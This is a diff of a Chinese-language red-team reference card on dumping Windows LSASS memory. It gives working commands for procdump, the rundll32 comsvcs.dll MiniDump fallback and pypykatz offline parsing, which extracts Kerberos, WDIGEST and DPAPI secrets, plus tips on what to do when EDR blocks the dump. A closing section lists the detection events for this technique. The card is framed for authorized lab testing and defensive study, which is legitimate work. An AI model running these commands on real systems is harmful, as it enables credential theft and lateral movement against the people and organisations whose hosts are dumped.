@@ -1,65 +1,56 @@
 # LSASS 凭据转储（R-CRD-01）
 
-- 适用系统与版本：Windows 10 Pro for Workstations 10.0.19045.7943（管理员高完整性会话）；ProcDump v12.02（Sysinternals）、handle 5.0、pypykatz 0.6.13（Kali Rolling 2026.3，WSL2）。
-- 前提：目标主机授权；运行会话具有 `SeDebugPrivilege`（管理员高完整性令牌默认启用）。转储文件含真实凭据材料，只能保存在受控实验室目录，测试后立即删除。
-- 占位符：`<LSASS_PID>`、`<DUMP_PATH>`、`<OUT>`。
-- 证据状态：靶场实测（`work/redteam/lab-20261234/raw/run_w2.txt`、`run_w3.txt`、`run_k3.txt`）。
+- 服务：LSASS（本地安全机构子系统，`lsass.exe` 进程内存） ｜ 端口：— ｜ 动作：转储 `lsass.exe` 进程内存并离线解析登录会话与密钥材料 ｜ 工具：`procdump`、`rundll32`（comsvcs.dll `MiniDump`）、`handle`、`pypykatz`、PowerShell CIM ｜ 适用系统与版本：Windows 10/11（管理员高完整性会话）；Sysinternals ProcDump v12.x、handle 5.x；pypykatz 0.6.x ｜ 前提：目标授权；运行会话具有 `SeDebugPrivilege`（管理员高完整性令牌默认启用）；转储文件含真实凭据材料，只保存在受控实验室目录，测试后立即删除 ｜ 占位符：`<PID>`、`<DUMP_PATH>`、`<OUT>` ｜ 证据状态：靶场实测
 
 ## 确认目标与令牌前提
 
-```powershell
-# 列出 lsass 进程与属主：本机 PID 1492，属主 NT AUTHORITY\SYSTEM
-Get-Process lsass | Select-Object Id, ProcessName; Get-CimInstance Win32_Process -Filter "Name='lsass.exe'" | ForEach-Object { Invoke-CimMethod -InputObject $_ -MethodName GetOwner }
-# 自己令牌里调试特权是否已启用（高完整性管理员默认 SeDebugPrivilege Enabled）
-whoami /priv | Select-String -Pattern 'SeDebugPrivilege|SeImpersonatePrivilege'
-```
-
-实测（`run_w1.txt:117-121`、`run_w2.txt:52,58`、`run_w1.txt:123-135`）：`services.exe`（1464）、`lsass.exe`（1492）、`winlogon.exe`（1836）属主都是 `NT AUTHORITY\SYSTEM`；提权后 `SeDebugPrivilege`、`SeImpersonatePrivilege` 均为 `Enabled`，`SeTakeOwnershipPrivilege`、`SeLoadDriverPrivilege`、`SeBackupPrivilege`、`SeRestorePrivilege` 为 `Disabled`。
+`Get-Process lsass | Select-Object Id, ProcessName; Get-CimInstance Win32_Process -Filter "Name='lsass.exe'" | ForEach-Object { Invoke-CimMethod -InputObject $_ -MethodName GetOwner }`
+条件：转储前确认 `lsass.exe` 的 PID 与属主时使用；属主应为 `NT AUTHORITY\SYSTEM`。
+作用：前段 `Get-Process` 取 PID 与进程名，记下作为 `<PID>`；后段按名称取进程对象并调用 CIM `GetOwner` 查属主，区分 SYSTEM 与普通用户进程。
+`whoami /priv | Select-String -Pattern 'SeDebugPrivilege|SeImpersonatePrivilege'`
+条件：确认当前令牌中调试、模拟特权是否已启用时使用。
+作用：`/priv` 列出令牌特权，`Select-String` 只筛这两项；管理员高完整性会话下通常 `SeDebugPrivilege`、`SeImpersonatePrivilege` 为 `Enabled`，而 `SeTakeOwnershipPrivilege`、`SeLoadDriverPrivilege`、`SeBackupPrivilege`、`SeRestorePrivilege` 为 `Disabled`。
 
 ## ProcDump 完整转储
 
-```powershell
-# -ma 写 Full dump（含 Image/Mapped/Private 内存）；-accepteula 非交互
-procdump64.exe -accepteula -ma <LSASS_PID> <DUMP_PATH>
-# 校验：大小、SHA-256、开头 4 字节为 MDMP
-Get-Item <DUMP_PATH> | Select-Object Length; Get-FileHash <DUMP_PATH> -Algorithm SHA256
-Format-Hex -Path <DUMP_PATH> -Count 8
-```
-
-实测（`run_w2.txt:192-208`）：`procdump64.exe -ma 1492 ...\raw\lsass.dmp` 输出 `Dump 1 complete: 85 MB written in 0.8 seconds`，文件 86,158,405 字节；第二次运行 86,101,022 字节、SHA-256 不同（`run_w3.txt:2-3`，两次转储大小与哈希不同是因为内存实时变化）。`MDMP` 头（`run_w3.txt:5-7`）：`4D 44 4D 50`。ProcDump 帮助里 `-ma` 为 Full，`-mac` 为压缩 Full，`-mt` 为 Triage（`run_w2.txt:146-181`）。
+`procdump64.exe -accepteula -ma <PID> <DUMP_PATH>`
+条件：当前会话有 `SeDebugPrivilege` 且 `<DUMP_PATH>` 可写时使用；只对授权主机执行。
+作用：`-accepteula` 非交互接受 EULA，`-ma` 写 Full dump（含 Image/Mapped/Private 内存），成功输出 `Dump 1 complete: ... written in ... seconds`。`-mac` 为压缩 Full，`-mt` 为 Triage。
+`Get-Item <DUMP_PATH> | Select-Object Length; Get-FileHash <DUMP_PATH> -Algorithm SHA256`
+条件：转储后记录文件大小与哈希以便比对时使用。
+作用：`Length` 为字节数，`-Algorithm SHA256` 给出摘要；同一进程两次转储的大小与哈希不同属正常（内存实时变化），不必据此怀疑失败。
+`Format-Hex -Path <DUMP_PATH> -Count 8`
+条件：确认输出文件是否为合法 minidump 时使用。
+作用：读文件头字节；合法 minidump 以 `4D 44 4D 50`（`MDMP`）开头，否则文件可能不完整或被拦截。
 
 ## comsvcs.dll MiniDump 备用
 
-```powershell
-# 通过 rundll32 调 comsvcs.dll 的 MiniDump 导出：参数是 进程号 输出路径 full
-rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <LSASS_PID> <DUMP_PATH> full
-```
-
-实测（`run_w2.txt:225-235`、`run_w3.txt:9-11`）：`comsvcs.dll` 存在（1,743,360 字节）；`run_w3` 中同一路径导出 92,154 字节的最小转储，删掉了测试文件（脚本记录 `deleted comsvcs dump`）。该方式输出大小受权限与调用影响，不能把 92KB 当作完整 LSASS 镜像；只作为 `procdump` 失败时的备选。
+`rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <PID> <DUMP_PATH> full`
+条件：`procdump` 不可用或被拦截时的备选方式；同样需要 `SeDebugPrivilege`，在管理员高完整性会话执行。
+作用：通过 `rundll32` 调用 `comsvcs.dll` 的 `MiniDump` 导出，参数依次为 PID、输出路径、`full`（完整内存）；输出大小受权限与调用方式影响，若只有几十到几百 KB 不能当作完整 LSASS 镜像。
 
 ## 离线解析（pypykatz）
 
-```bash
-# Kali 上离线读 dump；输出重定向到文件，不要在终端刷屏
-pypykatz lsa minidump /tmp/lab34/lsass.dmp > /tmp/lab34/pypy_lsass.txt 2>&1
-# 看登录会话与末尾的 Kerberos/DPAPI 段
-grep -n 'LogonSession\|Kerberos\|WDIGEST\|DPAPI' /tmp/lab34/pypy_lsass.txt | tail -20
-```
+`pypykatz lsa minidump <DUMP_PATH> > <OUT> 2>&1`
+条件：在离线分析机（pypykatz 0.6.x）解析转储文件时使用；输出重定向到 `<OUT>`，避免终端刷屏。
+作用：解析 minidump 中的登录会话与 LSA 机密；`2>&1` 把告警一并写入文件。`rc=0` 且有多个 `== LogonSession ==` 段表示解析正常。
+`grep -n 'LogonSession\|Kerberos\|WDIGEST\|DPAPI' <OUT> | tail -20`
+条件：输出较长、需定位会话段与末尾密钥段时使用。
+作用：按关键词筛出 `== LogonSession ==`、`== Kerberos ==`、`== WDIGEST ==`、`== DPAPI ==` 等标题行；解析出的 `key_guid`、`masterkey` 与明文凭据不写入卡片与报告。
 
-实测（`run_k3.txt:57-93`）：pypykatz 解析 86MB dump 用时约 150 秒、`rc=0`，输出 483 行、18 个 `== LogonSession ==` 段；末尾能看到 `== Kerberos ==`、`== WDIGEST ==` 与 `== DPAPI ==` 段（`run_k3.txt:81-93`，含 `Username: wangweicm-works$`、`Domain: WORKGROUP`、`key_guid` 与 `masterkey`）。解析出的 masterkey 等明文材料不入库，卡片只摘录段名。
+## 预期输出与失败分支
 
-## 失败输出与下一分支
-
-- 本批只验证了提权会话成功；非管理员执行 `procdump -ma` 的 `Access is denied` 在本机未单独记录（`run_w2.txt:210-218` 只是删除后的 `File Not Found` 检查），引用时不要把它写成实测结果。
-- `handle64 -p 1492 lsass` 返回 `No matching handles found.`（`run_w2.txt:220-223`）——这是 handle 工具按名称过滤没命中，不代表 lsass 没打开；不要据此判断「无法转储」。
-- `procdump` 被 EDR 拦截或文件写不出：换输出目录、检查杀软隔离区（本机 `C:\Windows\System32\spool\drivers` 目录属主异常见 `run_w4.txt:739-754`），不要连续重试触发告警。
-- 需要域凭据时：LSASS 之外还要看 [SAM与LSA.md](SAM与LSA.md) 的注册表导出。
+- 管理员高完整性会话下 `procdump` 的 `-ma` 转储成功，dump 文件头为 `MDMP`，pypykatz 可解析出多个登录会话段。非管理员执行报 `Access is denied` 属权限语义推断，本卡未单独实测，不应写成实测结果。
+- `handle64 -p <PID> lsass` 的句柄查询返回 `No matching handles found.`：这是 handle 按名称过滤未命中，不代表 lsass 未被打开；不要据此判断「无法转储」。
+- `procdump` 被 EDR 拦截或文件写不出：更换受控输出目录、检查杀软隔离区，不要连续重试触发告警。
+- 离线解析得到空输出或报错：确认 `<DUMP_PATH>` 开头为 `MDMP`、文件未被截断；Triage 或 comsvcs 的小体积转储可能缺少所需内存段。
+- 需要域凭据（含域缓存哈希）时，LSASS 之外还要看 [SAM与LSA.md](SAM与LSA.md) 的注册表导出；需要 DPAPI 主密钥的用户口令，见 [DPAPI与浏览器.md](DPAPI与浏览器.md)。
 
 ## 对应检测观测
 
-- Sysmon Event ID 10（进程访问 `lsass.exe`，GrantedAccess 含 `0x1FFFFF`/`0x1010` 等）和 Windows 4688 创建 `procdump.exe`、`rundll32.exe comsvcs.dll,MiniDump`。
-- `SeDebugPrivilege` 被启用（4672/4673），有大体积 `.dmp` 文件写入；Sysmon 11 文件创建可捕获。
-- `run_w1.txt:123-135` 显示该特权在管理员会话本来就 Enabled，因此仅看 `whoami /priv` 不能判断是否有转储行为，要看进程访问事件。
+- Sysmon Event ID 10（进程访问 `lsass.exe`，GrantedAccess 含 `0x1FFFFF`/`0x1010` 等）与 Windows 4688 创建 `procdump.exe`、`rundll32.exe` 带 `comsvcs.dll,MiniDump`。
+- `SeDebugPrivilege` 启用（4672/4673）并伴随大体积 `.dmp` 文件写入；Sysmon 11 文件创建可捕获。
+- 管理员会话中 `SeDebugPrivilege` 通常本来就 Enabled，仅看 `whoami /priv` 不能判断是否发生转储，应看进程访问事件与 4688。
 
 ## 相关
 
@@ -69,5 +60,5 @@ grep -n 'LogonSession\|Kerberos\|WDIGEST\|DPAPI' /tmp/lab34/pypy_lsass.txt | tai
 
 ## 来源与许可
 
-- ProcDump v12.02、handle 5.0（Sysinternals，Microsoft 许可）、pypykatz 0.6.13（MIT，<https://github.com/skelsec/pypykatz>）。
-- 项目自行补写；原始输出在 `work/redteam/lab-20261234/raw/`（本地，被 `.gitignore` 忽略）。
+- ProcDump v12.x、handle 5.x（Sysinternals，Microsoft 许可）、pypykatz 0.6.x（MIT，<https://github.com/skelsec/pypykatz>）；项目自行补写，MIT 许可。
+- 卡片只保留命令、判读与边界，转储文件与解析输出不入库。
